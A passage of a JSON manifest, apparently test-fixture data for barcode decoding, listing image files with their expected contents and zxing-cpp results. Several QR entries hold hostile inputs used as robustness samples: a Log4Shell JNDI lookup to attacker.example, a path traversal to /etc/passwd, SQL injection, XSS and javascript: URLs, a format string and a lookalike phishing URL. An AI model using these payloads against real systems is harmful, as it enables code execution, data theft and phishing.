@@ -1,0 +1,1834 @@
+{
+  "linear_1d/australia_post.png": {
+    "format": "Australia Post",
+    "content": "96184209",
+    "zxing_cpp": []
+  },
+  "linear_1d/channel_code.png": {
+    "format": "Channel Code",
+    "content": "1234",
+    "zxing_cpp": []
+  },
+  "linear_1d/codabar.png": {
+    "format": "Codabar",
+    "content": "A40156B",
+    "zxing_cpp": [
+      {
+        "format": "Codabar",
+        "text": "A40156B"
+      }
+    ]
+  },
+  "linear_1d/code_11.png": {
+    "format": "Code 11",
+    "content": "123-45",
+    "zxing_cpp": []
+  },
+  "linear_1d/code_128.png": {
+    "format": "Code128",
+    "content": "test_files 123",
+    "zxing_cpp": [
+      {
+        "format": "Code 128",
+        "text": "test_files 123"
+      }
+    ]
+  },
+  "linear_1d/code_39.png": {
+    "format": "Code39",
+    "content": "TEST-FILES 123",
+    "zxing_cpp": [
+      {
+        "format": "Code 39",
+        "text": "TEST-FILES 123"
+      }
+    ]
+  },
+  "linear_1d/code_39_extended.png": {
+    "format": "Code39",
+    "content": "test_files",
+    "zxing_cpp": [
+      {
+        "format": "Code 39 Extended",
+        "text": "test_files"
+      }
+    ]
+  },
+  "linear_1d/code_93.png": {
+    "format": "Code93",
+    "content": "TEST93",
+    "zxing_cpp": [
+      {
+        "format": "Code 93",
+        "text": "TEST93"
+      }
+    ]
+  },
+  "linear_1d/ean_13.png": {
+    "format": "EAN-13",
+    "content": "590123412345",
+    "zxing_cpp": [
+      {
+        "format": "EAN-13",
+        "text": "5901234123457"
+      }
+    ]
+  },
+  "linear_1d/ean_13_addon_5.png": {
+    "format": "EAN-13",
+    "content": "590123412345+12345",
+    "zxing_cpp": [
+      {
+        "format": "EAN-13",
+        "text": "5901234123457"
+      }
+    ]
+  },
+  "linear_1d/ean_13_composite_cc_a.png": {
+    "format": "EAN-13 + CC",
+    "content": "[99]1234-abcd",
+    "zxing_cpp": [
+      {
+        "format": "EAN-13",
+        "text": "3312345678903"
+      }
+    ]
+  },
+  "linear_1d/ean_8.png": {
+    "format": "EAN-8",
+    "content": "9638507",
+    "zxing_cpp": [
+      {
+        "format": "EAN-8",
+        "text": "96385074"
+      }
+    ]
+  },
+  "linear_1d/gs1_128.png": {
+    "format": "GS1-128",
+    "content": "[01]09506000134352[10]ABC123",
+    "zxing_cpp": [
+      {
+        "format": "Code 128",
+        "text": "010950600013435210ABC123"
+      }
+    ]
+  },
+  "linear_1d/gs1_databar_expanded.png": {
+    "format": "DataBarExpanded",
+    "content": "[01]09506000134352[3103]000150",
+    "zxing_cpp": [
+      {
+        "format": "DataBar Expanded",
+        "text": "01095060001343523103000150"
+      }
+    ]
+  },
+  "linear_1d/gs1_databar_limited.png": {
+    "format": "DataBarLimited",
+    "content": "0950600013435",
+    "zxing_cpp": [
+      {
+        "format": "DataBar Limited",
+        "text": "0109506000134352"
+      }
+    ]
+  },
+  "linear_1d/gs1_databar_omni.png": {
+    "format": "DataBar",
+    "content": "0950600013435",
+    "zxing_cpp": [
+      {
+        "format": "DataBar Omni",
+        "text": "0109506000134352"
+      }
+    ]
+  },
+  "linear_1d/gs1_databar_stacked.png": {
+    "format": "DataBar",
+    "content": "0950600013435",
+    "zxing_cpp": [
+      {
+        "format": "DataBar Stacked",
+        "text": "0109506000134352"
+      }
+    ]
+  },
+  "linear_1d/interleaved_2_of_5.png": {
+    "format": "ITF",
+    "content": "12345678",
+    "zxing_cpp": [
+      {
+        "format": "ITF",
+        "text": "12345678"
+      }
+    ]
+  },
+  "linear_1d/isbn.png": {
+    "format": "ISBN",
+    "content": "9780306406157",
+    "zxing_cpp": [
+      {
+        "format": "EAN-13",
+        "text": "9780306406157"
+      }
+    ]
+  },
+  "linear_1d/itf_14.png": {
+    "format": "ITF",
+    "content": "1540014128876",
+    "zxing_cpp": [
+      {
+        "format": "ITF",
+        "text": "15400141288763"
+      }
+    ]
+  },
+  "linear_1d/japan_post.png": {
+    "format": "Japan Post",
+    "content": "15400233-16-4-205",
+    "zxing_cpp": []
+  },
+  "linear_1d/kix_netherlands.png": {
+    "format": "KIX",
+    "content": "2500GG30250",
+    "zxing_cpp": []
+  },
+  "linear_1d/korea_post.png": {
+    "format": "Korea Post",
+    "content": "123456",
+    "zxing_cpp": []
+  },
+  "linear_1d/logmars.png": {
+    "format": "LOGMARS",
+    "content": "TESTFILES",
+    "zxing_cpp": [
+      {
+        "format": "Code 39",
+        "text": "TESTFILES"
+      }
+    ]
+  },
+  "linear_1d/msi_plessey.png": {
+    "format": "MSI Plessey",
+    "content": "1234567",
+    "zxing_cpp": []
+  },
+  "linear_1d/pharmacode.png": {
+    "format": "Pharmacode",
+    "content": "1234",
+    "zxing_cpp": []
+  },
+  "linear_1d/planet.png": {
+    "format": "PLANET",
+    "content": "12345678901",
+    "zxing_cpp": []
+  },
+  "linear_1d/postnet.png": {
+    "format": "POSTNET",
+    "content": "12345",
+    "zxing_cpp": []
+  },
+  "linear_1d/pzn.png": {
+    "format": "PZN",
+    "content": "123456",
+    "zxing_cpp": [
+      {
+        "format": "Pharmazentralnummer",
+        "text": "-01234562"
+      }
+    ]
+  },
+  "linear_1d/royal_mail_rm4scc.png": {
+    "format": "RM4SCC",
+    "content": "SN34RD1A",
+    "zxing_cpp": []
+  },
+  "linear_1d/telepen.png": {
+    "format": "Telepen",
+    "content": "Test",
+    "zxing_cpp": [
+      {
+        "format": "Telepen Alpha",
+        "text": "Test"
+      }
+    ]
+  },
+  "linear_1d/upc_a.png": {
+    "format": "UPC-A",
+    "content": "03600029145",
+    "zxing_cpp": [
+      {
+        "format": "EAN-13",
+        "text": "0036000291452"
+      }
+    ]
+  },
+  "linear_1d/upc_e.png": {
+    "format": "UPC-E",
+    "content": "0123456",
+    "zxing_cpp": [
+      {
+        "format": "UPC-E",
+        "text": "0012345000065"
+      }
+    ]
+  },
+  "linear_1d/upu_s10.png": {
+    "format": "UPU S10",
+    "content": "EE876543216CA",
+    "zxing_cpp": [
+      {
+        "format": "Code 128",
+        "text": "EE876543216CA"
+      }
+    ]
+  },
+  "linear_1d/usps_intelligent_mail.png": {
+    "format": "USPS Intelligent Mail",
+    "content": "00270123456200800001-12345",
+    "zxing_cpp": []
+  },
+  "linear_1d/vin.png": {
+    "format": "VIN",
+    "content": "1M8GDM9AXKP042788",
+    "zxing_cpp": [
+      {
+        "format": "Code 39",
+        "text": "1M8GDM9AXKP042788"
+      }
+    ]
+  },
+  "matrix_2d/aztec.png": {
+    "format": "Aztec",
+    "content": "aztec test_files",
+    "zxing_cpp": [
+      {
+        "format": "Aztec",
+        "text": "aztec test_files"
+      }
+    ]
+  },
+  "matrix_2d/aztec_boarding_pass_bcbp.png": {
+    "format": "Aztec",
+    "content": "M1DOE/JANE            EABC123 OSLBGOSK 0123 351Y012A0001 100",
+    "zxing_cpp": [
+      {
+        "format": "Aztec",
+        "text": "M1DOE/JANE            EABC123 OSLBGOSK 0123 351Y012A0001 100"
+      }
+    ]
+  },
+  "matrix_2d/aztec_rune.png": {
+    "format": "Aztec Rune",
+    "content": "123",
+    "zxing_cpp": [
+      {
+        "format": "Aztec",
+        "text": "123"
+      }
+    ]
+  },
+  "matrix_2d/codablock_f.png": {
+    "format": "Codablock-F",
+    "content": "codablock-f test_files",
+    "zxing_cpp": [
+      {
+        "format": "Code 128",
+        "text": "dcoda"
+      },
+      {
+        "format": "Code 128",
+        "text": "+bloc"
+      },
+      {
+        "format": "Code 128",
+        "text": ",k-f "
+      },
+      {
+        "format": "Code 128",
+        "text": "-test"
+      },
+      {
+        "format": "Code 128",
+        "text": "._fil"
+      },
+      {
+        "format": "Code 128",
+        "text": "/esyX"
+      }
+    ]
+  },
+  "matrix_2d/code_16k.png": {
+    "format": "Code 16K",
+    "content": "code 16k test",
+    "zxing_cpp": []
+  },
+  "matrix_2d/code_49.png": {
+    "format": "Code 49",
+    "content": "CODE 49 TEST",
+    "zxing_cpp": []
+  },
+  "matrix_2d/code_one.png": {
+    "format": "Code One",
+    "content": "code one",
+    "zxing_cpp": []
+  },
+  "matrix_2d/data_matrix.png": {
+    "format": "DataMatrix",
+    "content": "data matrix test_files",
+    "zxing_cpp": [
+      {
+        "format": "Data Matrix",
+        "text": "data matrix test_files"
+      }
+    ]
+  },
+  "matrix_2d/data_matrix_gs1.png": {
+    "format": "DataMatrix",
+    "content": "[01]09506000134352[17]271231[10]ABC123",
+    "zxing_cpp": [
+      {
+        "format": "Data Matrix",
+        "text": "01095060001343521727123110ABC123"
+      }
+    ]
+  },
+  "matrix_2d/data_matrix_rectangular.png": {
+    "format": "DataMatrix",
+    "content": "rectangular data matrix",
+    "zxing_cpp": [
+      {
+        "format": "Data Matrix",
+        "text": "rectangular data matrix"
+      }
+    ]
+  },
+  "matrix_2d/dotcode.png": {
+    "format": "DotCode",
+    "content": "dotcode test_files",
+    "zxing_cpp": []
+  },
+  "matrix_2d/grid_matrix.png": {
+    "format": "Grid Matrix",
+    "content": "grid matrix",
+    "zxing_cpp": []
+  },
+  "matrix_2d/han_xin.png": {
+    "format": "Han Xin",
+    "content": "han xin 汉信码",
+    "zxing_cpp": []
+  },
+  "matrix_2d/maxicode.png": {
+    "format": "MaxiCode",
+    "content": "maxicode test_files",
+    "zxing_cpp": [
+      {
+        "format": "MaxiCode",
+        "text": "maxicode test_files"
+      }
+    ]
+  },
+  "matrix_2d/micro_pdf417.png": {
+    "format": "MicroPDF417",
+    "content": "micro pdf417",
+    "zxing_cpp": [
+      {
+        "format": "MicroPDF417",
+        "text": "micro pdf417"
+      }
+    ]
+  },
+  "matrix_2d/pdf417.png": {
+    "format": "PDF417",
+    "content": "pdf417 test_files",
+    "zxing_cpp": [
+      {
+        "format": "PDF417",
+        "text": "pdf417 test_files"
+      }
+    ]
+  },
+  "matrix_2d/pdf417_boarding_pass_bcbp.png": {
+    "format": "PDF417",
+    "content": "M1DOE/JANE            EABC123 OSLBGOSK 0123 351Y012A0001 100",
+    "zxing_cpp": [
+      {
+        "format": "PDF417",
+        "text": "M1DOE/JANE            EABC123 OSLBGOSK 0123 351Y012A0001 100"
+      }
+    ]
+  },
+  "matrix_2d/pdf417_compact.png": {
+    "format": "PDF417",
+    "content": "compact pdf417",
+    "zxing_cpp": [
+      {
+        "format": "PDF417",
+        "text": "compact pdf417"
+      }
+    ]
+  },
+  "matrix_2d/pdf417_driver_license_aamva.png": {
+    "format": "PDF417",
+    "content": "@\n\u001e\rANSI 636000100002DL00410000ZV00000000DLDAQT64235789\nDCSDOE\nDACJANE\nDBB01011990\nDBA01012030\nDAJOS\r",
+    "zxing_cpp": [
+      {
+        "format": "PDF417",
+        "text": "@\n\u001e\rANSI 636000100002DL00410000ZV00000000DLDAQT64235789\nDCSDOE\nDACJANE\nDBB01011990\nDBA01012030\nDAJOS\r"
+      }
+    ]
+  },
+  "matrix_2d/ultracode_colour.png": {
+    "format": "Ultracode",
+    "content": "ultracode test_files",
+    "zxing_cpp": []
+  },
+  "qr/content/alphanumeric.png": {
+    "format": "QR Code",
+    "content": "HTTPS://EXAMPLE.COM/TEST-FILES",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "HTTPS://EXAMPLE.COM/TEST-FILES"
+      }
+    ]
+  },
+  "qr/content/ansi_escape.png": {
+    "format": "QR Code",
+    "content": "\u001b[2J\u001b[31mterminal was cleared\u001b[0m",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "\u001b[2J\u001b[31mterminal was cleared\u001b[0m"
+      }
+    ]
+  },
+  "qr/content/binary_all_bytes.png": {
+    "format": "QR Code",
+    "content": "hex:000102030405060708090a0b0c0d0e0f101112131415161718191a1b1c1d1e1f202122232425262728292a2b2c2d2e2f303132333435363738393a3b3c3d3e3f404142434445464748494a4b4c4d4e4f505152535455565758595a5b5c5d5e5f606162636465666768696a6b6c6d6e6f707172737475767778797a7b7c7d7e7f808182838485868788898a8b8c8d8e8f909192939495969798999a9b9c9d9e9fa0a1a2a3a4a5a6a7a8a9aaabacadaeafb0b1b2b3b4b5b6b7b8b9babbbcbdbebfc0c1c2c3c4c5c6c7c8c9cacbcccdcecfd0d1d2d3d4d5d6d7d8d9dadbdcdddedfe0e1e2e3e4e5e6e7e8e9eaebecedeeeff0f1f2f3f4f5f6f7f8f9fafbfcfdfeff",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "\u0000\u0001\u0002\u0003\u0004\u0005\u0006\u0007\b\t\n\u000b\f\r\u000e\u000f\u0010\u0011\u0012\u0013\u0014\u0015\u0016\u0017\u0018\u0019\u001a\u001b\u001c\u001d\u001e\u001f !\"#$%&'()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[\\]^_`abcdefghijklmnopqrstuvwxyz{|}~ ¡¢£¤¥¦§¨©ª«¬­®¯°±²³´µ¶·¸¹º»¼½¾¿ÀÁÂÃÄÅÆÇÈÉÊËÌÍÎÏÐÑÒÓÔÕÖ×ØÙÚÛÜÝÞßàáâãäåæçèéêëìíîïðñòóôõö÷øùúûüýþÿ"
+      }
+    ]
+  },
+  "qr/content/bitcoin_bip21.png": {
+    "format": "QR Code",
+    "content": "bitcoin:bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4?amount=0.001&label=test_files",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "bitcoin:bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4?amount=0.001&label=test_files"
+      }
+    ]
+  },
+  "qr/content/email_matmsg.png": {
+    "format": "QR Code",
+    "content": "MATMSG:TO:jane.doe@example.com;SUB:test_files;BODY:Hello there;;",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "MATMSG:TO:jane.doe@example.com;SUB:test_files;BODY:Hello there;;"
+      }
+    ]
+  },
+  "qr/content/emvco_pix.png": {
+    "format": "QR Code",
+    "content": "00020126420014br.gov.bcb.pix0120jane.doe@example.com52040000530398654041.005802BR5910TEST FILES6009SAO PAULO62070503***6304B565",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "00020126420014br.gov.bcb.pix0120jane.doe@example.com52040000530398654041.005802BR5910TEST FILES6009SAO PAULO62070503***6304B565"
+      }
+    ]
+  },
+  "qr/content/epc_sepa_girocode.png": {
+    "format": "QR Code",
+    "content": "BCD\n002\n1\nSCT\n\nTest Files\nDE89370400440532013000\nEUR1.00\n\n\nFake payment",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "BCD\n002\n1\nSCT\n\nTest Files\nDE89370400440532013000\nEUR1.00\n\n\nFake payment"
+      }
+    ]
+  },
+  "qr/content/ethereum_eip681.png": {
+    "format": "QR Code",
+    "content": "ethereum:0x0000000000000000000000000000000000000000@1?value=1e15",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "ethereum:0x0000000000000000000000000000000000000000@1?value=1e15"
+      }
+    ]
+  },
+  "qr/content/eu_dcc_hc1.png": {
+    "format": "QR Code",
+    "content": "HC1:6BFOXN*TS0BI/$D.1B6KCQNLGKE10G3H0L%8E*0",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "HC1:6BFOXN*TS0BI/$D.1B6KCQNLGKE10G3H0L%8E*0"
+      }
+    ]
+  },
+  "qr/content/format_string.png": {
+    "format": "QR Code",
+    "content": "%s%s%s%n",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "%s%s%s%n"
+      }
+    ]
+  },
+  "qr/content/geo.png": {
+    "format": "QR Code",
+    "content": "geo:59.9139,10.7522?q=Oslo",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "geo:59.9139,10.7522?q=Oslo"
+      }
+    ]
+  },
+  "qr/content/gs1_digital_link.png": {
+    "format": "QR Code",
+    "content": "https://id.gs1.org/01/09506000134352/10/ABC123",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://id.gs1.org/01/09506000134352/10/ABC123"
+      }
+    ]
+  },
+  "qr/content/gs1_fnc1.png": {
+    "format": "QR Code",
+    "content": "[01]09506000134352[17]271231[10]ABC123",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "01095060001343521727123110ABC123"
+      }
+    ]
+  },
+  "qr/content/hibc_health_industry.png": {
+    "format": "QR Code",
+    "content": "A123BJC5D6E71",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "+A123BJC5D6E71G"
+      }
+    ]
+  },
+  "qr/content/kanji_mode.png": {
+    "format": "QR Code",
+    "content": "点茗漢字",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "点茗漢字"
+      }
+    ]
+  },
+  "qr/content/log4shell.png": {
+    "format": "QR Code",
+    "content": "${jndi:ldap://attacker.example/a}",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "${jndi:ldap://attacker.example/a}"
+      }
+    ]
+  },
+  "qr/content/magnet.png": {
+    "format": "QR Code",
+    "content": "magnet:?xt=urn:btih:0000000000000000000000000000000000000000&dn=test_files",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "magnet:?xt=urn:btih:0000000000000000000000000000000000000000&dn=test_files"
+      }
+    ]
+  },
+  "qr/content/mailto.png": {
+    "format": "QR Code",
+    "content": "mailto:jane.doe@example.com?subject=test_files&body=Hello%20there",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "mailto:jane.doe@example.com?subject=test_files&body=Hello%20there"
+      }
+    ]
+  },
+  "qr/content/mecard.png": {
+    "format": "QR Code",
+    "content": "MECARD:N:Doe,Jane;TEL:+4755500000;EMAIL:jane.doe@example.com;;",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "MECARD:N:Doe,Jane;TEL:+4755500000;EMAIL:jane.doe@example.com;;"
+      }
+    ]
+  },
+  "qr/content/null_byte.png": {
+    "format": "QR Code",
+    "content": "before\u0000after",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "before\u0000after"
+      }
+    ]
+  },
+  "qr/content/numeric.png": {
+    "format": "QR Code",
+    "content": "0123456789012345678901234567890123456789",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "0123456789012345678901234567890123456789"
+      }
+    ]
+  },
+  "qr/content/otpauth_migration.png": {
+    "format": "QR Code",
+    "content": "otpauth-migration://offline?data=CjQKCkhlbGxvId6tvu8SFGphbmUuZG9lQGV4YW1wbGUuY29tGgp0ZXN0X2ZpbGVzIAEoATACEAEYASAAKBE%3D",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "otpauth-migration://offline?data=CjQKCkhlbGxvId6tvu8SFGphbmUuZG9lQGV4YW1wbGUuY29tGgp0ZXN0X2ZpbGVzIAEoATACEAEYASAAKBE%3D"
+      }
+    ]
+  },
+  "qr/content/otpauth_totp.png": {
+    "format": "QR Code",
+    "content": "otpauth://totp/test_files:jane.doe@example.com?secret=JBSWY3DPEHPK3PXP&issuer=test_files&algorithm=SHA1&digits=6&period=30",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "otpauth://totp/test_files:jane.doe@example.com?secret=JBSWY3DPEHPK3PXP&issuer=test_files&algorithm=SHA1&digits=6&period=30"
+      }
+    ]
+  },
+  "qr/content/path_traversal.png": {
+    "format": "QR Code",
+    "content": "../../../../etc/passwd",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "../../../../etc/passwd"
+      }
+    ]
+  },
+  "qr/content/smart_health_card.png": {
+    "format": "QR Code",
+    "content": "shc:/567629095243206034602924374044603122295953265460346029254077280433602870286471674522280928644559520540605736016804533031220842706331303022626730315338040300713832747176246541381110354155293730627142706867423068627038254276606652693054083331226929382406323054653638030770386063425965210336377663053367522020012020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "shc:/567629095243206034602924374044603122295953265460346029254077280433602870286471674522280928644559520540605736016804533031220842706331303022626730315338040300713832747176246541381110354155293730627142706867423068627038254276606652693054083331226929382406323054653638030770386063425965210336377663053367522020012020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020202020"
+      }
+    ]
+  },
+  "qr/content/sms.png": {
+    "format": "QR Code",
+    "content": "SMSTO:+4755500000:hello from test_files",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "SMSTO:+4755500000:hello from test_files"
+      }
+    ]
+  },
+  "qr/content/sql_injection.png": {
+    "format": "QR Code",
+    "content": "' OR '1'='1' --",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "' OR '1'='1' --"
+      }
+    ]
+  },
+  "qr/content/swiss_qr_bill.png": {
+    "format": "QR Code",
+    "content": "SPC\n0200\n1\nCH4431999123000889012\nS\nTest Files\nTeststrasse\n1\n8000\nZurich\nCH\n\n\n\n\n\n\n\n1.00\nCHF\nS\nJane Doe\nTestweg\n2\n3000\nBern\nCH\nQRR\n210000000003139471430009017\nFake bill\nEPD",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "SPC\n0200\n1\nCH4431999123000889012\nS\nTest Files\nTeststrasse\n1\n8000\nZurich\nCH\n\n\n\n\n\n\n\n1.00\nCHF\nS\nJane Doe\nTestweg\n2\n3000\nBern\nCH\nQRR\n210000000003139471430009017\nFake bill\nEPD"
+      }
+    ]
+  },
+  "qr/content/tel.png": {
+    "format": "QR Code",
+    "content": "tel:+4755500000",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "tel:+4755500000"
+      }
+    ]
+  },
+  "qr/content/text_ascii.png": {
+    "format": "QR Code",
+    "content": "Hello, test_files!",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Hello, test_files!"
+      }
+    ]
+  },
+  "qr/content/text_latin1.png": {
+    "format": "QR Code",
+    "content": "Blåbærsyltetøy",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Blåbærsyltetøy"
+      }
+    ]
+  },
+  "qr/content/text_utf8_eci.png": {
+    "format": "QR Code",
+    "content": "Blåbærsyltetøy, Ελληνικά, 日本語, 🦀",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Blåbærsyltetøy, Ελληνικά, 日本語, 🦀"
+      }
+    ]
+  },
+  "qr/content/text_utf8_no_eci.png": {
+    "format": "QR Code",
+    "content": "Blåbærsyltetøy, Ελληνικά, 日本語, 🦀",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "Blåbærsyltetøy, Ελληνικά, 日本語, 🦀"
+      }
+    ]
+  },
+  "qr/content/upnqr_slovenia.png": {
+    "format": "QR Code",
+    "content": "UPNQR\n\n\n\n\nJane Doe\nTestna 1\n1000 Ljubljana\n00000000100\n\n\nOTHR\nFake payment\n\nSI56020170014356205\nSI00\nTest Files\nTestna 2\n1000 Ljubljana\n",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "UPNQR\n\n\n\n\nJane Doe\nTestna 1\n1000 Ljubljana\n00000000100\n\n\nOTHR\nFake payment\n\nSI56020170014356205\nSI00\nTest Files\nTestna 2\n1000 Ljubljana\n"
+      }
+    ]
+  },
+  "qr/content/url.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files"
+      }
+    ]
+  },
+  "qr/content/url_data_html.png": {
+    "format": "QR Code",
+    "content": "data:text/html,<script>alert(1)</script>",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "data:text/html,<script>alert(1)</script>"
+      }
+    ]
+  },
+  "qr/content/url_javascript.png": {
+    "format": "QR Code",
+    "content": "javascript:alert(document.domain)",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "javascript:alert(document.domain)"
+      }
+    ]
+  },
+  "qr/content/url_lookalike_phishing.png": {
+    "format": "QR Code",
+    "content": "https://login.example.com.account-verify.example/session?next=%2Fpay",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://login.example.com.account-verify.example/session?next=%2Fpay"
+      }
+    ]
+  },
+  "qr/content/vcard.png": {
+    "format": "QR Code",
+    "content": "BEGIN:VCARD\nVERSION:4.0\nFN:Jane Doe\nN:Doe;Jane;;;\nEMAIL:jane.doe@example.com\nTEL:+47-555-00000\nEND:VCARD",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "BEGIN:VCARD\nVERSION:4.0\nFN:Jane Doe\nN:Doe;Jane;;;\nEMAIL:jane.doe@example.com\nTEL:+47-555-00000\nEND:VCARD"
+      }
+    ]
+  },
+  "qr/content/vevent.png": {
+    "format": "QR Code",
+    "content": "BEGIN:VEVENT\nSUMMARY:test_files release\nDTSTART:20261217T120000Z\nDTEND:20261217T130000Z\nEND:VEVENT",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "BEGIN:VEVENT\nSUMMARY:test_files release\nDTSTART:20261217T120000Z\nDTEND:20261217T130000Z\nEND:VEVENT"
+      }
+    ]
+  },
+  "qr/content/wifi.png": {
+    "format": "QR Code",
+    "content": "WIFI:T:WPA;S:test_files;P:p4ssw0rd;H:false;;",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "WIFI:T:WPA;S:test_files;P:p4ssw0rd;H:false;;"
+      }
+    ]
+  },
+  "qr/content/wifi_escaped_hidden.png": {
+    "format": "QR Code",
+    "content": "WIFI:T:WPA;S:semi\\;colon\\,comma\\:colon\\\\backslash;P:\"p4ss;w0rd\";H:true;;",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "WIFI:T:WPA;S:semi\\;colon\\,comma\\:colon\\\\backslash;P:\"p4ss;w0rd\";H:true;;"
+      }
+    ]
+  },
+  "qr/content/xss.png": {
+    "format": "QR Code",
+    "content": "<img src=x onerror=alert(1)>",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "<img src=x onerror=alert(1)>"
+      }
+    ]
+  },
+  "qr/damaged/all_finder_patterns_erased.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/barrel_distortion.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/blur_gaussian_r2.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/blur_gaussian_r4.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/blur_gaussian_r8.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/blur_motion.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/cropped_bottom.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/cropped_corner_finder_missing.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/finder_pattern_top_left_erased.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/flipped_modules_1pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/flipped_modules_1pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/flipped_modules_3pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/flipped_modules_3pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/flipped_modules_8pct_ec_h.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/flipped_modules_8pct_ec_l.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/format_information_inverted.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/halftone_dithered.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": []
+  },
+  "qr/damaged/jpeg_quality_5.jpg": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
+      {
+        "format": "QR Code",
+        "text": "https://example.com/test_files/image/barcode/qr"
+      }
+    ]
+  },
+  "qr/damaged/low_contrast.png": {
+    "format": "QR Code",
+    "content": "https://example.com/test_files/image/barcode/qr",
+    "zxing_cpp": [
